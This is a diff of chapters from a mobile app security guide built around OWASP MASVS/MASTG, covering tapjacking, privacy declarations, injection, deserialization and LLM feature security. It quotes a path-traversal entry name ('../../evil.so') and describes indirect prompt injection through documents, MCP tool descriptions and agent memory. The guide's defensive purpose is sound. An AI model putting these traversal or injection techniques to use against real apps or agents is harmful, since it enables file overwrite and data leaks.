+Two details help. From Android 14, a view with `filterTouchesWhenObscured="true"` gets the same protection automatically. From Android 16, the protection also blocks taps that such a service injects with `dispatchGesture` ([Android Developers](https://developer.android.com/privacy-and-security/risks/tapjacking)). There's a cost: password managers and automation tools that aren't accessibility tools lose the view too, so support Autofill on sign-in fields ([`MASTG-BEST-0075`](https://mas.owasp.org/MASTG/best-practices/MASTG-BEST-0075/)).
 
-**Notifications.** Lock-screen notifications are visible without unlocking. A notification containing a one-time code defeats the code. On Android, set `VISIBILITY_PRIVATE` with a redacted public version. On iOS, keep secrets out of the payload altogether (`MASWE-0037`, `MASTG-TEST-0315`, `MASTG-DEMO-0078`).
+Google Play and Play Protect act against non-tools that claim the flag ([Android Developers Blog](https://android-developers.googleblog.com/2025/12/enhancing-android-security-stop-malware.html)). See `MASWE-0040`, `MASTG-TEST-0403`, and `MASTG-TEST-0404`.
+
+**Overlay attacks (tapjacking).** Another app draws over yours, so the user thinks they're tapping your button and is tapping something else, or the reverse. Since Android 12, the system blocks touches that pass through most untrusted overlays from other apps. For windows drawn with `SYSTEM_ALERT_WINDOW`, and for animations, it blocks them only when the overlay's opacity is 0.8 or more. Partial occlusion, where the overlay covers everything *except* your button, has no default protection ([Android Developers](https://developer.android.com/privacy-and-security/risks/tapjacking)).
+
+Protect sensitive screens with `Window.setHideOverlayWindows(true)` (API 31+, requires the `HIDE_OVERLAY_WINDOWS` permission) and `filterTouchesWhenObscured` on the critical views. See `MASWE-0039`, `MASTG-BEST-0040`, `MASTG-TEST-0340` (which replaces the deprecated `MASTG-TEST-0035`), `MASTG-DEMO-0103`, and `MASTG-DEMO-0105`.
+
+**Notifications.** Lock-screen notifications are visible without unlocking. A notification containing a one-time code defeats the code. On Android, set `VISIBILITY_PRIVATE` with a redacted public version. On iOS, keep secrets out of the payload altogether (`MASWE-0037`, `MASTG-TEST-0315`, `MASTG-DEMO-0078`). The push service also handles the payload on its way to the phone. Send "you have a new message" and let the app fetch the content after sign-in, or encrypt the data end to end, as Google recommends for sensitive content ([Firebase](https://firebase.google.com/docs/cloud-messaging/encryption)).
 
 ### 17.7 The pattern behind all of it
 
 Every item in this chapter is the same idea in a different form: **a channel exists, another app can use it, and your code trusted what came through.**
 
-So the question to ask of any component, link, or share point is: *if a hostile app on this device used this, what could it do?* Answer that for each entry point and you've covered the category.
+So ask one question of every component, link, and share point: *if a hostile app on this device used this, what could it do?* Answer that for each entry point and you've covered the category.
 
 ---
 
@@ -654,7 +727,7 @@ The Digital Asset Links file that makes `autoVerify` real, served at `https://ap
 }]
 ```
 
-The fingerprint is the SHA-256 of your *app signing* certificate. With Play App Signing, copy it from the **App signing key** section in **Play Console → Protected with Play → Play Store distribution → Go to Play app signing** (Google's upload-key reset steps reach the same page through **Play Store protection → Manage Play app signing**) ([Play Console Help](https://support.google.com/googleplay/android-developer/answer/9842756)).
+The fingerprint is the SHA-256 of your *app signing* certificate. With Play App Signing, copy it from the **App signing key** section in Play Console. The path is **Protected with Play → Play Store distribution → Go to Play app signing** ([Play Console Help](https://support.google.com/googleplay/android-developer/answer/9842756)). Google's upload-key reset steps reach the same page through **Play Store protection → Manage Play app signing**.
 
 Then treat the link's contents as hostile anyway:
 
@@ -863,11 +936,11 @@ adb shell 'content query --uri content://com.example.app.provider/orders --proje
 
 ## Chapter 18: Permissions and privacy
 
-In January 2024 the US Federal Trade Commission banned the data broker X-Mode Social and its successor Outlogic from selling sensitive location data. The FTC alleged that the company had sold precise location data, tied to mobile advertising IDs and not anonymized, that could track people's visits to medical clinics, places of worship, and domestic-abuse shelters ([FTC, 2024](https://www.ftc.gov/news-events/news/press-releases/2024/01/ftc-order-prohibits-data-broker-x-mode-social-outlogic-selling-sensitive-location-data)). Part of that data came from an SDK that other developers embedded in their own apps. According to the FTC, X-Mode gave those apps sample privacy disclosures that didn't tell users who would receive their location. The developers had asked for location permission for their own features, and the SDK used it too.
+In January 2024 the US Federal Trade Commission banned the data broker X-Mode Social and its successor Outlogic from selling sensitive location data. The FTC alleged that the company had sold precise location data that wasn't anonymized and was tied to mobile advertising IDs. That data could track people's visits to medical clinics, places of worship, and domestic-abuse shelters ([FTC, 2024](https://www.ftc.gov/news-events/news/press-releases/2024/01/ftc-order-prohibits-data-broker-x-mode-social-outlogic-selling-sensitive-location-data)). Part of that data came from an SDK that other developers embedded in their own apps. According to the FTC, X-Mode gave those apps sample privacy disclosures that didn't tell users who would receive their location. The developers had asked for location permission for their own features, and the SDK used it too.
 
 Privacy joined MASVS as a full category in v2.1.0, with four controls (`MASVS-PRIVACY-1` to `4`) and thirteen weaknesses (`MASWE-0066` to `MASWE-0078`). It arrived because regulation arrived, and because "we collect this because it was easy" stopped being acceptable.
 
-This chapter is short and practical. Most of it is about asking for less, and knowing what your SDKs do with what you asked for.
+This chapter is short and practical. Most of it is about asking for less, and knowing what your SDKs do with what you asked for. By the end you'll be able to cut your permission list, and check your store declarations against what your app really sends.
 
 ### 18.1 Permissions: ask for less, later, and explain why
 
@@ -881,8 +954,16 @@ Five habits. The theme running through all of them is asking for less.
 | Ongoing gallery access | **Android 14+:** users can grant *selected photos* only (`READ_MEDIA_VISUAL_USER_SELECTED`), so handle partial access. **iOS 14+:** limited library access |
 | Location for a city-level feature | Approximate location: `ACCESS_COARSE_LOCATION` on Android; on iOS users can turn off *Precise*, so design for it |
 | Talk to devices on the Wi-Fi | **Android 17:** `ACCESS_LOCAL_NETWORK` is required when targeting API 37, unless you use a system device picker |
+| Let the user pick a contact | **Android 17:** the Android Contact Picker, instead of `READ_CONTACTS` |
+| Read a one-time code from an SMS | **Android:** the SMS Retriever or SMS User Consent API, instead of SMS permissions. For most apps targeting API 37, Android 17 holds back a standard SMS with a code for three hours, unless it uses the SMS Retriever or WebOTP format ([Android 17 behavior changes](https://developer.android.com/about/versions/17/behavior-changes-17)) |
 
-Google Play enforces the first row. Since 28 May 2025, under Play's Photo and Video Permissions policy, only apps whose core function needs broad access may request `READ_MEDIA_IMAGES` or `READ_MEDIA_VIDEO`, and they must justify it in a declaration. Everyone else uses the picker ([Play Console Help](https://support.google.com/googleplay/android-developer/answer/16935362)).
+Google Play enforces several of these rows with a declaration you must justify ([Play Console Help](https://support.google.com/googleplay/android-developer/answer/16935362)):
+
+- **Photos and videos, since 28 May 2025.** Only apps whose core function needs broad access may request `READ_MEDIA_IMAGES` or `READ_MEDIA_VIDEO`. Everyone else uses the picker.
+- **Contacts, from 27 January 2027.** Apps targeting API 37 or higher may request `READ_CONTACTS` only if the Contact Picker isn't enough.
+- **Local network, from 25 August 2027.** Apps targeting API 37 or higher must justify `ACCESS_LOCAL_NETWORK`. The declaration form opens in June 2027.
+
+Play also restricts the SMS and call-log permissions ([Play Console Help](https://support.google.com/googleplay/android-developer/answer/10208820)). Treat those two, plus drawing over other apps, accessibility, and installing packages, as fraud-relevant. They are the permissions banking malware wants, so a reviewer will ask why you need them *(reasoned)*.
 
 **Check the merged manifest, not just yours.** Third-party SDKs declare their own permissions, and those merge into your app. An analytics library that quietly adds location access has made a privacy declaration on your behalf. `MASTG-TEST-0254` looks for dangerous permissions, and `0255` for permissions that aren't minimized.
 
@@ -890,7 +971,7 @@ Google Play enforces the first row. Since 28 May 2025, under Play's Photo and Vi
 
 **Handle denial gracefully.** A feature that breaks or nags when a permission is declined is a bug. Users may also revoke later, and since Android 11 the system auto-resets permissions for apps the user hasn't opened in months (`MASTG-TEST-0257`). At the time of writing, `0255`, `0256`, and `0257` are placeholder pages in the MASTG. The weakness is defined, but the test procedure isn't written yet.
 
-**On iOS, minimize entitlements too** (`MASTG-BEST-0051`, `MASTG-TEST-0362`), and write accurate purpose strings, the text users see when you ask. A vague or wrong purpose string is both an App Review problem and a `MASTG-TEST-0360` finding.
+**On iOS, minimize entitlements too** (`MASTG-BEST-0051`, `MASTG-TEST-0362`), and write accurate purpose strings, the text users see when you ask. A vague or wrong purpose string is both an App Review problem and a `MASTG-TEST-0360` finding. A missing one is worse: the access fails, and the app might crash ([Apple](https://developer.apple.com/documentation/uikit/requesting-access-to-protected-resources)). An entitlement with no matching feature in your code is attack surface nobody uses, so remove it.
 
 ### 18.2 Identifiers and tracking
 
@@ -904,7 +985,7 @@ Google Play enforces the first row. Since 28 May 2025, under Play's Photo and Vi
 | iOS `identifierForVendor` | Your vendor's apps on this device | Resets when all your apps are removed | The same |
 | An ID your server generates | Your account system | You decide | Anything tied to a signed-in user |
 
-Don't use hardware identifiers to build a persistent profile the user can't reset. Don't fingerprint a device to defeat the reset the platform gave the user. Both stores treat that as a policy violation, not just a privacy concern. The platforms keep closing fingerprinting surfaces: on Android 16, for example, `MediaStore#getVersion()` is unique per app for apps targeting API 36.
+Don't use hardware identifiers (IMEI, serial number, MAC address) to build a persistent profile the user can't reset ([Android Developers](https://developer.android.com/identity/user-data-ids)). Don't fingerprint a device to defeat the reset the platform gave the user. Both stores treat that as a policy violation, not just a privacy concern. The platforms keep closing fingerprinting surfaces: on Android 16, for example, `MediaStore#getVersion()` is unique per app for apps targeting API 36.
 
 Where you don't need identity, **anonymize or pseudonymize** (`MASWE-0067`). Aggregate counts rather than per-user events. Truncate what you don't need at full precision. Use coarse location rather than exact coordinates if coarse answers your question.
 
@@ -915,15 +996,23 @@ Where you don't need identity, **anonymize or pseudonymize** (`MASWE-0067`). Agg
 Practically, each store has its own declaration, and each must match what your app *and its SDKs* do (`MASWE-0073`):
 
 - **Google Play: the Data safety section.** A form in Play Console declaring what you collect, what you share, and why.
-- **Apple: privacy "nutrition labels"** in App Store Connect, plus a **privacy manifest** (`PrivacyInfo.xcprivacy`) in your app and in each SDK. The manifest declares collected data types, tracking domains, and the reason you call each **required-reason API**. Those are APIs Apple has flagged as usable for fingerprinting, such as file timestamps, system boot time, and `UserDefaults`. Since 1 May 2024, App Store Connect rejects uploads that call these APIs, directly or through an SDK, without an approved reason ([Apple](https://developer.apple.com/news/upcoming-requirements/)). Commonly used third-party SDKs on Apple's list must also ship their own manifest and a signature.
+- **Apple: privacy "nutrition labels"** in App Store Connect, plus a **privacy manifest** (`PrivacyInfo.xcprivacy`) in your app and in each SDK. The manifest declares collected data types, tracking domains, and the reason you call each **required-reason API**. Those are APIs Apple has flagged as usable for fingerprinting, such as file timestamps, system boot time, disk space, active keyboards, and `UserDefaults`. Since 1 May 2024, App Store Connect rejects uploads that call these APIs, directly or through an SDK, without an approved reason ([Apple](https://developer.apple.com/news/upcoming-requirements/)). Commonly used third-party SDKs on Apple's list must also ship their own manifest and a signature.
 
-Your **tracking domain declarations** must be complete (`MASWE-0074`, `MASTG-TEST-0281`). On iOS this is enforced at runtime: if the user hasn't granted tracking permission, connections to domains listed in `NSPrivacyTrackingDomains` fail. Your privacy policy must be accurate and reachable (`MASWE-0072`). Defaults must favor privacy (`MASWE-0071`), and consent must be unambiguous, not pre-ticked (`MASWE-0078`). Users need a real way to see and delete their data (`MASWE-0076`, `MASWE-0077`). Apple requires in-app account deletion for any app that lets users create an account.
+Your **tracking domain declarations** must be complete (`MASWE-0074`, `MASTG-TEST-0281`). If your app or an SDK tracks users, set `NSPrivacyTracking` to `true` and list the domains in `NSPrivacyTrackingDomains`. On iOS this is enforced at runtime: if the user hasn't granted tracking permission, connections to the listed domains fail.
+
+The rest of the category is a short list:
+
+- Your privacy policy must be accurate and reachable (`MASWE-0072`).
+- Defaults must favor privacy (`MASWE-0071`), and consent must be unambiguous, not pre-ticked (`MASWE-0078`).
+- Users need a real way to see and delete their data (`MASWE-0076`, `MASWE-0077`). Apple requires in-app account deletion for any app that lets users create an account.
 
 The engineering consequence people miss: **you can't declare accurately unless you know what leaves the device.** `MASTG-TEST-0206` is "Undeclared PII in Network Traffic Capture", and `MASTG-DEMO-0009` shows how to detect it. Run it on your own app and compare what you see against your declaration. Teams are routinely surprised, usually by an SDK.
 
 ### 18.4 Third-party SDKs are your responsibility
 
 An analytics, ads, crash, or attribution SDK runs inside your app with your permissions, and its network calls are your data flows. On Android, `MASTG-TEST-0318` and `0319` look for SDK APIs known to handle sensitive user data. They sit under `MASWE-0073` (inadequate data collection declarations), because your declaration must cover what your SDKs collect. `MASTG-DEMO-0081` shows sensitive user data reaching an analytics SDK, caught with Frida.
+
+A common leak is a line of your own code: an email address or phone number passed as the analytics user ID or as an event property *(reasoned)*. Send a random ID your server generates instead.
 
 Before adding one, ask: what does it collect, where does it send it, can I configure it down, and does my declaration cover it? Check the **Google Play SDK Index**, which lists widely used SDKs with their permissions and flags versions that have known policy or security issues. Play Console and Android Studio surface those flags against your own dependencies. On iOS, read the SDK's privacy manifest before you read its marketing. After adding it, capture its traffic and confirm the answers.
 
@@ -955,7 +1044,7 @@ You don't need to be a lawyer, but you should know the main rules. Chapter 30 co
 
 **GDPR** (EU and UK variants) requires a lawful basis for processing, data minimization, purpose limitation, rights of access and deletion, and breach notification. Under the EU GDPR, fines for the most serious breaches reach €20 million or 4% of worldwide annual turnover, whichever is higher; the UK version caps them at £17.5 million or 4%. **CCPA**, as amended by the CPRA, gives California residents similar rights, including opting out of the sale or sharing of their data. Many other jurisdictions now have comparable laws.
 
-**The EU Digital Markets Act** changes your threat model rather than your data practices. Since iOS 17.4, users in the EU can install iOS apps from alternative marketplaces. "Only Apple-reviewed code runs on this iPhone" is no longer a safe assumption there, and a modified copy of your app is easier to distribute.
+**The EU Digital Markets Act** changes your threat model rather than your data practices. Since iOS 17.4, users in the EU can install iOS apps from alternative marketplaces. Apple now also supports alternative distribution in Japan and Brazil ([Apple](https://support.apple.com/en-us/118110)). "Only Apple-reviewed code runs on this iPhone" is no longer a safe assumption in those places, and a modified copy of your app is easier to distribute.
 
 **Store policies** move faster than laws. Both Apple and Google will reject or remove an app whose declarations don't match its behavior, and that lands on you in days, not years.
 
@@ -982,13 +1071,23 @@ The practical takeaway: collect less, declare accurately, verify what leaves the
 
 In 2018 Snyk published **Zip Slip**: archive-extraction code in thousands of projects, across many languages, wrote each entry to `destination + entryName` without checking the result. An entry named `../../evil.so` landed outside the destination directory and overwrote whatever was there ([Snyk, 2018](https://security.snyk.io/research/zip-slip-vulnerability)). Six years later Dirty Stream (Chapter 17) was the same bug arriving through a content provider instead of a ZIP file. Android 14 finally made `ZipFile` and `ZipInputStream` reject entries containing `..` or starting with `/` for apps targeting API 34. The bug class didn't go away.
 
-`MASVS-CODE-4` asks that "the app validates and sanitizes all untrusted inputs." That sentence is easy to agree with and hard to apply, because the difficult part is recognizing what counts as untrusted.
+`MASVS-CODE-4` asks that "the app validates and sanitizes all untrusted inputs." That sentence is easy to agree with and hard to apply, because the difficult part is recognizing what counts as untrusted. By the end of this chapter you'll be able to name every untrusted input in your app, and apply one rule that stops most injection bugs.
 
 ### 19.1 What "untrusted input" actually includes
 
 Everything on this list is attacker-controllable, and each one is a real finding class.
 
-Network responses, **including from your own backend**, which could be compromised or proxied. Deep link and URL parameters. Intent extras and IPC payloads. Content read through a content provider, **including its file names**. Files the user picks or another app hands you. QR codes and NFC tags. Clipboard contents. WebView messages. Push notification payloads. Model output from an LLM (Chapter 20). And user-typed text, which is the one everybody remembers.
+- Network responses, **including from your own backend**, which could be compromised or proxied
+- Deep link and URL parameters
+- Intent extras and IPC payloads
+- Content read through a content provider, **including its file names**
+- Files the user picks or another app hands you
+- QR codes and NFC tags
+- Clipboard contents
+- WebView messages
+- Push notification payloads
+- Model output from an LLM (Chapter 20)
+- User-typed text, which is the one everybody remembers
 
 If you only validate the last item, you've validated the least likely attack.
 
@@ -1000,7 +1099,7 @@ Four habits turn validation from a chore into something that holds.
 
 **Validate at the trust boundary**, as soon as data enters, not deep inside business logic where three call sites bypass the check.
 
-**Validate type, range, length, format, and meaning.** A quantity should be a positive integer within a sane bound. A file path should resolve inside the directory you expect. A URL should have an `https` scheme and a host on your allowlist.
+**Validate type, range, length, format, and meaning.** A quantity should be a positive integer within a sane bound. A file path should resolve inside the directory you expect. A URL should have an `https` scheme and a host on your allowlist. In native code, check the length before you copy: a Java string copied into a fixed C buffer with `strcpy` can write past the end. Use `snprintf` with the buffer size.
 
 **Fail closed.** When validation fails, reject. Don't proceed with a "sensible default".
 
@@ -1010,13 +1109,17 @@ Injection has a reputation for being many different bugs. It's one bug in differ
 
 **Injection** happens when data gets interpreted as code or as a command. The shape is the same everywhere: you built a string, and part of the string came from an attacker.
 
-**SQL injection.** Build a query by concatenation and the input changes the query. Fix: parameterized queries, always. Room's `@Query` with bound parameters is safe. String concatenation in a raw query isn't, and neither is a `@RawQuery` built from strings (`MASTG-TEST-0339`).
+**SQL injection.** Build a query by concatenation and the input changes the query. Fix: parameterized queries, always. Room's `@Query` with bound parameters is safe. String concatenation in a raw query isn't, and neither is a `@RawQuery` built from strings (`MASTG-TEST-0339`). The same goes for SQLite libraries in React Native and Flutter: put `?` in the query and pass the values separately.
 
-**Path traversal.** A filename containing `../` escapes the directory you meant. Fix: canonicalize the path and confirm it's still inside your intended directory before opening it. Better still, don't use the supplied name at all.
+**Path traversal.** A filename containing `../` escapes the directory you meant. Fix: resolve the canonical path (§17.2) and confirm it's still inside your intended directory before opening it. Better still, don't use the supplied name at all. ZIP entry names need the same check: that is Zip Slip.
 
-**Command injection.** Passing input into a shell. Fix: don't invoke shells with user data. If you must run a process, use an argument array rather than a command string.
+**Command injection.** Passing input into a shell. Fix: don't invoke shells with user data. If you must run a process, use an argument array rather than a command string. A React Native or Flutter native module that runs a command or opens a path sent from JavaScript or Dart is the same bug one layer down.
 
-**Cross-site scripting in WebViews.** Input rendered into HTML executes as JavaScript. Fix: escape on output, and see Chapter 16.
+**Code built from strings.** `eval` and `new Function` run whatever text they're given. Fix: parse data with `JSON.parse`, and never build JavaScript from input.
+
+**Cross-site scripting in WebViews.** Input rendered into HTML executes as JavaScript. Fix: escape on output, set text with `textContent` rather than `innerHTML`, and see Chapter 16.
+
+**XML external entities.** An XML document can name a file or URL for the parser to include, so a hostile document can read local files. Fix: keep external entities off. On iOS, leave `XMLParser.shouldResolveExternalEntities` at `false`, its default ([Apple](https://developer.apple.com/documentation/foundation/xmlparser/shouldresolveexternalentities)).
 
 **Log injection.** Input containing newlines forges log entries. Fix: sanitize before logging, and don't log user content you don't need.
 
@@ -1033,9 +1136,9 @@ This one is less famous than injection and can be more severe, because it can ha
 Practically:
 
 - **Prefer schema-driven formats.** JSON parsed into declared types (`kotlinx.serialization`, Swift `Codable`) or Protocol Buffers only build the types you declared.
-- **Android.** Avoid Java `Serializable` on input from other apps. When reading intent extras, use the type-safe getters: `getParcelableExtra(name, Class)` on API 33+, or `IntentCompat.getParcelableExtra` on older versions.
-- **iOS.** Never use `NSKeyedUnarchiver.unarchiveObject(with:)`, which was deprecated in iOS 12 and builds whatever the archive names. Use `unarchivedObject(ofClass:from:)` with `NSSecureCoding`, which limits construction to the classes you list.
-- **Everywhere.** Never deserialize data from an intent, a deep link, a URL scheme, or a file picker without constraining the types.
+- **Android.** Avoid Java `Serializable` on input from other apps, and never call `ObjectInputStream.readObject()` on bytes you didn't write yourself. It can build any serializable class in your app that the bytes name. When reading intent extras, use the type-safe getters: `getParcelableExtra(name, Class)` on API 33+, or `IntentCompat.getParcelableExtra` on older versions.
+- **iOS.** Never use `NSKeyedUnarchiver.unarchiveObject(with:)`, which was deprecated in iOS 12 and builds whatever the archive names. `unarchiveTopLevelObjectWithData(_:)` has the same problem. Use `unarchivedObject(ofClass:from:)` with `NSSecureCoding`, which limits construction to the classes you list.
+- **Everywhere.** Never deserialize data from an intent, a deep link, a URL scheme, or a file picker without constraining the types. Watch for JSON libraries that let the data name the class, such as Jackson with default typing turned on.
 
 ### 19.5 Dynamic code loading
 
@@ -1047,18 +1150,23 @@ Android enforces part of this at runtime. When you target API 34, any DEX, JAR, 
 
 Dynamic code defeats code signing, one of the platform guarantees from Chapter 0.4. If you're loading a DEX file, a dynamic library, or a script from the network, that's a design to revisit. Over-the-air "code push" tools for React Native and similar frameworks live in the interpreted-code exemption. They still need their bundles signed and verified before use, or whoever controls the update channel controls your app *(reasoned)*.
 
+What that means for the common tools:
+
+- **Expo (`expo-updates`).** Signing is opt-in. Generate a key pair with `npx expo-updates codesigning:generate`, ship the certificate in the app, and sign each update. The app checks each update's signature against that certificate. Expo offers it only on its Production and Enterprise plans, and a build whose certificate has expired stops applying updates ([Expo](https://docs.expo.dev/eas-update/code-signing/)).
+- **CodePush.** Microsoft retired App Center, which hosted it, on 31 March 2025 ([Microsoft](https://learn.microsoft.com/en-us/appcenter/retirement)). If you still use it, you run the update server yourself, so its access control is now your job.
+
 ### 19.6 Free compiler protections, and platform currency
 
-`MASWE-0045` is "Compiler-Provided Security Features Not Used", and the fix is usually flipping a build setting. For native code that means **position-independent code** and **stack canaries** (`MASTG-TEST-0222`, `0223` on Android; `0228`, `0229` on iOS), plus **ARC** on iOS (`MASTG-TEST-0230`). These cost nothing and blunt whole classes of memory-corruption exploitation. Modern toolchains enable most of them by default. Android has refused to run non-PIE executables since Android 5.0, and the NDK's default flags include a stack protector. So the finding is usually a prebuilt third-party library, or a build script that overrides the defaults.
+`MASWE-0045` is "Compiler-Provided Security Features Not Used", and the fix is usually flipping a build setting. For native code that means **position-independent code** and **stack canaries** (`MASTG-TEST-0222`, `0223` on Android; `0228`, `0229` on iOS), plus **ARC** on iOS (`MASTG-TEST-0230`). These cost nothing and blunt whole classes of memory-corruption exploitation. On Android, check two more: RELRO, which makes the linker's tables read-only after loading, and `FORTIFY_SOURCE`, which adds bounds checks to common C functions. Modern toolchains enable most of them by default. Android has refused to run non-PIE executables since Android 5.0, and the NDK's default flags include a stack protector. So the finding is usually a prebuilt third-party library, or a build script that overrides the defaults.
 
 You may see the older `MASTG-TEST-0044` and `MASTG-TEST-0087` ("Make Sure That Free Security Features Are Activated") cited for this. **Both are deprecated v1 tests**, superseded by the atomic v2 tests above. The old title is a hint about how often these protections weren't switched on.
 
 Two newer native-code items belong on the same list:
 
-- **Hardware memory safety on Apple silicon.** Xcode's **Enhanced Security** capability opts your app into pointer authentication (the `arm64e` ABI) and, on hardware with Apple's Memory Integrity Enforcement (the iPhone 17 family and iPhone Air), memory tagging ([Apple Security Research](https://security.apple.com/blog/memory-integrity-enforcement/)). It's worth evaluating for apps with significant native or C/C++ code.
-- **16 KB page sizes on Android.** Not a security control, but it forces the same work. Android 15 introduced devices with 16 KB memory pages. Google Play has required 16 KB support for new apps and updates targeting API 35+ since 1 November 2025 (some existing apps were granted extensions), and from 1 February 2027 Play will not accept updates that lack it ([Android Developers](https://developer.android.com/guide/practices/page-sizes); §6.7 covers the SQLCipher case). If you ship native libraries you must rebuild them 16 KB-aligned (NDK r28+ does this by default; NDK r27 and older need the linker flags `-Wl,-z,max-page-size=16384` and `-Wl,-z,common-page-size=16384`) and package them with AGP 8.5.1+. While you are rebuilding, check the hardening flags too.
+- **Hardware memory safety on Apple silicon.** Xcode's **Enhanced Security** capability opts your app into pointer authentication (the `arm64e` ABI) and, on supported hardware, memory tagging. Apple calls the tagging feature Memory Integrity Enforcement ([Apple Security Research](https://security.apple.com/blog/memory-integrity-enforcement/)). It needs an A19 chip or later on iPhone and iPad, or an M5 or later on Mac and Vision Pro ([Apple](https://developer.apple.com/documentation/xcode/enabling-enhanced-security-for-your-app)). It's worth evaluating for apps with significant native or C/C++ code.
+- **16 KB page sizes on Android.** Not a security control, but it forces the same work. Android 15 introduced devices with 16 KB memory pages. Google Play has required 16 KB support for new apps and updates targeting API 35+ since 1 November 2025, with extensions for some existing apps. From 1 February 2027 Play will not accept updates that lack it ([Android Developers](https://developer.android.com/guide/practices/page-sizes); §6.7 covers the SQLCipher case). If you ship native libraries, you must rebuild them 16 KB-aligned and package them with AGP 8.5.1+. NDK r28+ aligns by default. NDK r27 and older need the linker flags `-Wl,-z,max-page-size=16384` and `-Wl,-z,common-page-size=16384`. While you are rebuilding, check the hardening flags too.
 
-Related, and easy to defer forever: **keep your platform floor current.** `MASWE-0041` and `MASWE-0042` cover running on and targeting recent platform versions, and `MASTG-BEST-0010` covers `minSdkVersion`. Old API levels reopen attack classes the platform already closed. An old `minSdkVersion` also means your security code has to handle devices where the modern primitive doesn't exist. The stores set a moving floor for you. Since 31 August 2026 Google Play requires new apps and updates to target API 36. Since 28 April 2026 App Store Connect requires builds made with Xcode 26 and the iOS 26 SDK.
+Related, and easy to defer forever: **keep your platform floor current.** `MASWE-0041` and `MASWE-0042` cover running on and targeting recent platform versions, and `MASTG-BEST-0010` covers `minSdkVersion`. Old API levels reopen attack classes the platform already closed. An old `minSdkVersion` also means your security code has to handle devices where the modern primitive doesn't exist. Below API 24, for example, Android ignores your network security configuration and trusts certificate authorities the user installed (Chapter 8). The stores set a moving floor for you. Since 31 August 2026 Google Play requires new apps and updates to target API 36. Since 28 April 2026 App Store Connect requires builds made with Xcode 26 and the iOS 26 SDK, and since 9 September 2026 an upload must target iOS 13 or later ([Apple](https://developer.apple.com/news/upcoming-requirements/)).
 
 And keep the **update path** working: `MASWE-0043` and `MASVS-CODE-2` ask for a mechanism to enforce updates. When you ship a security fix, users need to receive it. Play's in-app updates API and a server-side minimum-version check are the usual tools. Without one, a security fix reaches only the users who choose to install it (Chapter 24).
 
@@ -1175,13 +1283,15 @@ In June 2025 Microsoft patched **EchoLeak** (CVE-2025-32711) in Microsoft 365 Co
 
 Many mobile teams now ship an AI feature, and not all of them threat model it. Unlike a year ago, primary guidance now exists. OWASP maintains a Top 10 for LLM applications, Google publishes AI risk guidance for Android developers ([Android Developers](https://developer.android.com/privacy-and-security/risks/ai-risks/risks-mitigations)), and Apple has a WWDC session on exactly this.
 
-Some vocabulary first. A **large language model (LLM)** is a model that generates text from a prompt. A **tool** (or *function*, or on Apple platforms an **App Intent**) is an action your app lets the model trigger. An **agent** is a model allowed to choose and call tools in a loop.
+Some vocabulary first. A **large language model (LLM)** is a model that generates text from a prompt. A **tool** (or *function*, or on Apple platforms an **App Intent**) is an action your app lets the model trigger. An **agent** is a model allowed to choose and call tools in a loop. **MCP** (Model Context Protocol) is a common standard for offering tools to an agent, and an **MCP server** is the program that offers them.
+
+By the end of this chapter you'll be able to draw where untrusted text enters your AI feature, and put ordinary code between the model and anything that matters.
 
 ### 20.1 If the user can influence the prompt, what can the prompt influence?
 
 This is the question that matters most, and it has a precise shape.
 
-A language model with **tool access** is a new execution path into your system. Content the model reads becomes, in effect, instructions it may act on. That is **indirect prompt injection**. The attack arrives not in the user's own message but in something the model consumes: a scanned document, a shared file, a web page, a message from another user, an email body, or a calendar entry.
+A language model with **tool access** is a new execution path into your system. Content the model reads becomes, in effect, instructions it may act on. That is **indirect prompt injection**. The attack doesn't arrive in the user's own message. It arrives in something the model reads: a scanned document, a shared file, a web page, an email body, a calendar entry, or a message from another user.
 
 The correct mental model is one you already have: **treat model output exactly as you treat WebView content.** It's untrusted. Validate it before it reaches anything that changes state. Never interpolate it into a privileged call without checks.
 
@@ -1190,31 +1300,49 @@ Apple's WWDC26 session divides the defenses into two layers, and the split is us
 - **Prompt-level mitigations** reduce the chance the model is fooled. Keep sensitive data out of the context so it can't be exfiltrated. Use **spotlighting**: wrap untrusted content in delimiters that tell the model it is data, not instructions. Apple is explicit that spotlighting is *probabilistic*. A clever injection can defeat it.
 - **Action-level mitigations** limit the damage when the model *is* fooled, and they're deterministic. Require user confirmation before any tool with side effects runs: money, messages, posting, deletion. Require the device to be unlocked for sensitive actions, because an agent may be reachable from the lock screen. For App Intents, set `authenticationPolicy` and use `requestConfirmation()` (`MASTG-KNOW-0129`, "App Intents and AI Agent Exposure").
 
-Treat each tool or App Intent as an exported entry point, exactly like an exported activity (§17.1). This is also specifically a *mobile* problem, not only a backend one, because the mobile client is where untrusted content enters: the camera, the share sheet, the clipboard, the WebView, the file picker. Your existing input validation was designed for form fields, not for content a model will interpret.
+Treat each tool or App Intent as an exported entry point, exactly like an exported activity (§17.1). System assistants can now call into apps this way:
+
+- **Android AppFunctions** (Android 16+, an experimental preview) lets an app offer functions to agents on the device. Google compares such an app to an on-device MCP server. Callers need the `EXECUTE_APP_FUNCTIONS` permission ([Android Developers](https://developer.android.com/ai/appfunctions)).
+- **Siri AI** can run any app's App Intents, in a developer preview that began with the iOS 27.3 betas. App Store submissions open in the spring ([Apple](https://developer.apple.com/news/?id=gdk2umrf)).
+
+If your app runs its own agent, or calls an MCP server, five more rules apply:
+
+- **A tool's description is untrusted text.** The model reads it, so a hostile server can hide instructions there. The MCP specification tells clients to treat tool annotations as untrusted unless the server is trusted ([MCP](https://modelcontextprotocol.io/specification/2026-07-28/server/tools)). Pin the servers and versions you use, and read the descriptions. Pinning doesn't help if the pinned version was already hostile (LLM01).
+- **Give each tool one narrow job.** A tool that can fetch any URL or run any query does more than its name admits. Run it with the signed-in user's rights, not with a shared service account (LLM03).
+- **Check the chain, not only each call.** "Read contacts" and "send message" are each harmless, and together they leak data. Ask for confirmation when private data is about to reach a tool that sends *(reasoned)*.
+- **Guard the agent's memory.** One injected instruction saved to memory reaches every later session that reads it. Require approval before the agent saves anything that reads like an instruction (LLM01).
+- **Set hard limits.** Cap steps, time, and cost for each run, and stop when a cap is hit (LLM06, §20.4).
+
+The LLM numbers refer to the [OWASP 2026 text](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/tree/main/2026/final), introduced below.
+
+This is also specifically a *mobile* problem, not only a backend one, because the mobile client is where untrusted content enters: the camera, the share sheet, the clipboard, the WebView, the file picker. Your existing input validation was designed for form fields, not for content a model will interpret.
 
 ```mermaid
 flowchart TB
-    subgraph device["On the device"]
-        inp["Untrusted input: camera, share sheet,<br/>files, web, messages"]
-        app["App: redact, spotlight, minimize"]
-        gate{{"Deterministic gate: validate output,<br/>confirm side effects"}}
-        tools["Tools / App Intents"]
